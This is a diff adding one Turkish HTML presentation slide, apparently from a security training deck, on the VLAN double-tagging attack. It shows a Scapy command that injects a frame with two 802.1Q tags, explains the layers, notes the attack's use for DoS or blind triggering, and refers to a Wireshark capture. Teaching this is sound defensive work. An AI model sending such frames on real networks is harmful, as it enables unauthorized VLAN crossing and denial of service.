@@ -1,0 +1,56 @@
+<!-- SLIDE 54: Double Tagging Scapy & Wireshark -->
+<section>
+  <h2><i class="fa-solid fa-terminal highlight-htb"></i> Double Tagging: Scapy & Paket Analizi</h2>
+  <p class="slide-subtitle" style="margin-bottom: 0.8rem;">
+    Python Scapy ile çift 802.1Q etiketli paket enjeksiyonu ve Wireshark doğrulaması.
+  </p>
+
+  <!-- Üst Kısım: Scapy Kod Bloğu + Açıklama Kartı -->
+  <div class="grid-2" style="margin-bottom: 0.8rem; align-items: stretch;">
+    <!-- Sol: Scapy Terminal Penceresi -->
+    <div>
+      <div class="terminal-header">
+        <span class="terminal-dot dot-red"></span>
+        <span class="terminal-dot dot-yellow"></span>
+        <span class="terminal-dot dot-green"></span>
+        <span class="terminal-title">attacker@kali:~# scapy (python3)</span>
+      </div>
+      <pre style="margin: 0; max-height: 220px; font-size: 0.82em;"><code class="language-python">sendp(
+  Ether(dst='ff:ff:ff:ff:ff:ff', src='00:17:5a:ed:7a:f0') /
+  Dot1Q(vlan=1) /   # Dış Etiket (Outer / Native VLAN)
+  Dot1Q(vlan=20) /  # İç Etiket (Inner / Hedef Kurban VLAN)
+  IP(dst='255.255.255.255', src='192.168.1.1') /
+  ICMP(),
+  iface='eth2'
+)</code></pre>
+    </div>
+
+    <!-- Sağ: Katman ve Saldırı Analizi Kartı -->
+    <div class="cyber-card" style="padding: 0.8rem 1rem;">
+      <div class="card-title" style="font-size: 1.05em; margin-bottom: 0.4rem;">
+        <span class="cyber-badge badge-htb">PAKET ANATOMİSİ</span> Katman Analizi
+      </div>
+      <ul style="font-size: 0.84em; margin-bottom: 0;">
+        <li>
+          <code>Dot1Q(vlan=1)</code>: İlk switch tarafından trunk'a gönderilirken soyulan dış katman (Native VLAN).
+        </li>
+        <li>
+          <code>Dot1Q(vlan=20)</code>: İkinci switch'in kurban portuna yönlendirmesini sağlayan iç katman.
+        </li>
+        <li>
+          <strong>Tek Yönlü (One-Way) Etki:</strong> Kurban yanıtı saldırgana dönemediği için bu yöntem <span class="highlight-red">DoS, UDP flood</span> veya körleme (blind) zafiyet tetikleme için elverişlidir.
+        </li>
+      </ul>
+    </div>
+  </div>
+
+  <!-- Alt Kısım: Wireshark Yakalama Çıktısı -->
+  <div style="text-align: center;">
+    <div style="display: inline-block; border-radius: 6px; overflow: hidden; border: 1px solid rgba(45, 226, 230, 0.4); box-shadow: 0 0 16px rgba(45, 226, 230, 0.2); max-width: 100%;">
+      <img src="media/scapy-vlan-hopping-attack_wireshark_result.png" alt="Wireshark Double Tagging Capture" style="max-height: 210px; width: auto; max-width: 100%; display: block; object-fit: contain;">
+    </div>
+    <div style="font-family: var(--font-mono); font-size: 0.78rem; color: var(--text-muted); margin-top: 0.4rem;">
+      <i class="fa-solid fa-magnifying-glass highlight-cyan"></i> Wireshark Çıktısı: Aynı Ethernet Frame'i İçinde İki Ardışık 802.1Q (ID: 1 ve ID: 20) Başlığı
+    </div>
+  </div>
+</section>
